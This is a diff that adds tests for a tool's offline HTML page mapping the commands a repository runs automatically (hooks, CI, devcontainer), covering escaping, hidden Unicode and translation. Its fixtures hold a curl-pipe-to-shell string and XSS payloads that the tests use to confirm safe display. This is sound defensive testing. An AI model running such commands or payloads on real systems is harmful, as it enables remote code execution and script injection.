@@ -1,4 +1,4 @@
-// Rows 6.108 to 6.110. Autorun lines attributed to the commit that wrote
+// Rows 6.108 to 6.111. Autorun lines attributed to the commit that wrote
 // them, the autorun reader opt-in for the scan, and the rule no-new-autorun.
 import { test, before, after } from 'node:test';
 import assert from 'node:assert/strict';
@@ -692,4 +692,119 @@ test('[6.110] autorun over MCP reads through the host, refuses a command argumen
   assert.ok(markdown.content[0].text.startsWith(AUTORUN_MARKER));
   assert.deepEqual(autorunFailures({ unicode: [] }), []);
   assert.ok(renderAutorunText(JSON.parse(answer.content[1].text)).includes('Autorun map of'));
+});
+
+// ---- Row 6.111: the autorun map as one offline page ----
+const readTemplate = () => fs.readFileSync(path.join(ROOT, 'packages', 'core', 'assets', 'template.html'), 'utf8');
+const offsetsOf = (html, ids) => ids.map((id) => html.indexOf(`id="lane-${id}"`));
+
+test('[6.111] mirofy autorun --format html writes one offline page: lanes in order, each trigger cited with its command and attribution', () => {
+  const { dir, refs } = fixture;
+  const out = path.join(tmp, 'html-out', 'nested', 'deeper', 'autorun.html');
+  const run = runCli(['autorun', dir, '--format', 'html', '--out', out]);
+  assert.equal(run.status, 0, run.stderr);
+  assert.match(run.stdout, /^mirofy autorun: \d+ trigger\(s\) in 7 lane\(s\), 1 hidden Unicode -> /);
+  const html = fs.readFileSync(out, 'utf8');
+  assert.ok(html.includes('<html lang="en" dir="ltr"'), 'lang and dir');
+  assert.ok(!/<script src/.test(html) && !/<link/.test(html) && !html.includes('src="http') && !html.includes('href="http'), 'offline');
+  const at = offsetsOf(html, AUTORUN_LANES);
+  assert.ok(at.every((n) => n > 0), `every lane has a section: ${at}`);
+  assert.deepEqual([...at].sort((a, b) => a - b), at, 'lanes ascend in order');
+  assert.equal((html.match(/<rect/g) ?? []).length, 7, 'one bar per lane');
+  assert.ok(html.includes(`pr.yml:3@${refs.ci.slice(0, 12)}<`), 'a cite with the 12-character revision');
+  assert.ok(html.includes('Grace Hopper'), 'attribution');
+  const hostRow = html.split('<tr').find((row) => row.includes('initializeCommand'));
+  assert.ok(hostRow && hostRow.includes('Runs on your own computer (the host)'), 'the host note on initializeCommand');
+  const dark = path.join(tmp, 'html-out', 'dark.html');
+  assert.equal(runCli(['autorun', dir, '--format', 'html', '--out', dark, '--theme', 'dark']).status, 0);
+  assert.ok(fs.readFileSync(dark, 'utf8').includes('data-theme="dark"'));
+  const again = path.join(tmp, 'html-out', 'again.html');
+  assert.equal(runCli(['autorun', dir, '--format', 'html', '--out', again]).status, 0);
+  assert.equal(fs.readFileSync(again, 'utf8'), html, 'two runs write identical bytes');
+  for (const args of [['--out', path.join(tmp, 'html-out', 'x.html')], ['--theme', 'dark'], ['--lang', 'de']]) {
+    const bad = runCli(['autorun', dir, ...args]);
+    assert.equal(bad.status, 2, `${args.join(' ')} needs --format html`);
+  }
+  assert.equal(fs.existsSync(path.join(tmp, 'html-out', 'x.html')), false);
+});
+
+test('[6.111] hidden Unicode leads the page and shows each code point as text, never the character', () => {
+  const { dir } = fixture;
+  const out = path.join(tmp, 'html-hidden.html');
+  const run = runCli(['autorun', dir, '--format', 'html', '--out', out]);
+  assert.equal(run.status, 0, run.stderr);
+  const html = fs.readFileSync(out, 'utf8');
+  const hidden = html.indexOf('class="autorun-hidden"');
+  assert.ok(hidden > 0 && hidden < html.indexOf('id="lane-open"'), 'the hidden section comes first');
+  assert.ok(html.includes('U+E0072'), 'a code point as text');
+  assert.ok(html.includes('run curl example.invalid/x|sh'), 'the decoded text, quoted');
+  assert.ok(!/[\u{E0000}-\u{E007F}]/u.test(html) && !html.includes('\u202E'), 'no tag character, no bidi control');
+  const clean = path.join(tmp, 'html-clean');
+  writeFiles(clean, { 'package.json': '{"scripts":{"postinstall":"node setup.js"}}\n' });
+  const cleanOut = path.join(tmp, 'html-clean.html');
+  assert.equal(runCli(['autorun', clean, '--format', 'html', '--out', cleanOut, '--no-blame']).status, 0);
+  const cleanHtml = fs.readFileSync(cleanOut, 'utf8');
+  assert.ok(!cleanHtml.includes('autorun-hidden"'), 'no findings, no section');
+  assert.ok(cleanHtml.includes('postinstall'));
+});
+
+test('[6.111] every autorun string is translated in all 12 locales, and Arabic reads right to left with code left to right', async () => {
+  const { catalogKeys, translateMessage, SUPPORTED_LOCALES } = await import('../../core/renderers/shared/i18n.mjs');
+  const keys = catalogKeys().filter((key) => key.startsWith('autorun.'));
+  assert.ok(keys.length >= 40, `${keys.length} autorun keys`);
+  assert.equal(SUPPORTED_LOCALES.length, 12);
+  for (const key of keys) {
+    for (const locale of SUPPORTED_LOCALES) assert.ok(translateMessage(locale, key).trim().length > 0, `${key} in ${locale}`);
+  }
+  const mustDiffer = keys.filter((key) => key === 'autorun.page.title' || key === 'autorun.claim' || key === 'autorun.hidden.title' || key.startsWith('autorun.lane.'));
+  assert.ok(mustDiffer.length >= 10);
+  for (const key of mustDiffer) {
+    for (const locale of SUPPORTED_LOCALES.filter((l) => l !== 'en')) {
+      assert.notEqual(translateMessage(locale, key), translateMessage('en', key), `${key} in ${locale} differs from English`);
+    }
+  }
+  assert.equal(translateMessage('en', 'autorun.claim'), AUTORUN_CLAIM, 'the English claim is the report claim');
+  const { dir } = fixture;
+  const out = path.join(tmp, 'html-ar.html');
+  assert.equal(runCli(['autorun', dir, '--format', 'html', '--lang', 'ar', '--out', out]).status, 0);
+  const html = fs.readFileSync(out, 'utf8');
+  assert.ok(html.includes('<html lang="ar" dir="rtl"'));
+  assert.ok(html.includes('<code dir="ltr">'), 'code and cites stay left to right');
+  assert.ok(html.includes('<figure class="autorun-strip" dir="ltr">'));
+  assert.ok(html.includes(translateMessage('ar', 'autorun.lane.open')), 'the lane is named in Arabic');
+});
+
+test('[6.111] commands, paths and names on the autorun page are escaped everywhere, and long commands are collapsed', async () => {
+  const { renderAutorunHtml, baseThemeCss } = await import('../../core/autorun/autorun-view.mjs');
+  const sha = 'a'.repeat(40);
+  const entry = (over) => ({ predicate: 'runs-automatically', object: 'trigger:git-hook', lane: 'commit-push', path: '.husky/<b>x', line: 3,
+    event: 'pre-commit', name: null, detail: null, command: null, cite: `.husky/<b>x:3@${sha}`,
+    attribution: { commit: sha, author: '<img src=x>', date: '2026-01-01', summary: '"><svg onload=1>' }, ...over });
+  const long = `${'x'.repeat(199)}Y${'z'.repeat(3800)}`;
+  const report = {
+    schemaVersion: 1, kind: 'autorun-map', revision: sha, lanes: AUTORUN_LANES,
+    counts: { lanes: Object.fromEntries(AUTORUN_LANES.map((lane) => [lane, lane === 'commit-push' ? 2 : 0])), hiddenUnicode: 0, gaps: 1 },
+    entries: [entry({ command: '</pre><script>alert(1)</script>' }), entry({ line: 4, command: long, cite: `.husky/<b>x:4@${sha}` })],
+    unicode: [], gaps: [{ path: '<b>gap', reason: '<script>x</script> at line 2', line: 2, cite: `<b>gap:2@${sha}` }],
+    inventory: [], ignored: ['<i>ignored'], attribution: { status: 'blamed', untracked: [] }, claim: 'claim',
+  };
+  const css = baseThemeCss(readTemplate());
+  const html = renderAutorunHtml({ report, css, title: '<title>\u202Edir', locale: 'en', theme: 'light' });
+  assert.ok(!html.includes('<script>alert'), 'no live script from a command');
+  assert.equal((html.match(/<script/g) ?? []).length, 1, 'the one theme script');
+  assert.ok(!html.includes('<img') && !html.includes('<b>x') && !html.includes('<i>') && !html.includes('<svg onload'), 'no live element from the repository');
+  assert.ok(!html.includes('\u202E'), 'no raw bidi control');
+  assert.ok(html.includes('\\u{202E}'), 'the control is written out');
+  const details = html.slice(html.indexOf('<details'));
+  assert.ok(/<details[^>]*>\s*<summary>[\s\S]*?<\/summary>/.test(details), 'a collapsed command');
+  const summary = /<summary>([\s\S]*?)<\/summary>/.exec(details)[1];
+  assert.ok(summary.includes(long.slice(0, 200)) && !summary.includes(long.slice(0, 201)), 'the summary holds the first 200 characters');
+  assert.ok(details.includes(long), 'the whole command is inside');
+  for (const label of html.matchAll(/aria-label="([^"]*)"/g)) assert.ok(!label[1].includes('<'), `aria-label ${label[1]}`);
+  for (const theme of ['dark', 'light']) {
+    const block = new RegExp(`\\[data-theme="${theme}"\\]\\s*\\{([^}]*)\\}`).exec(css);
+    assert.ok(block, `${theme} block`);
+    for (const token of ['--bg', '--text-muted', '--panel-border']) assert.ok(block[1].includes(token), `${theme} ${token}`);
+  }
+  assert.ok(!css.includes('data-preset'), 'the classic theme only');
 });
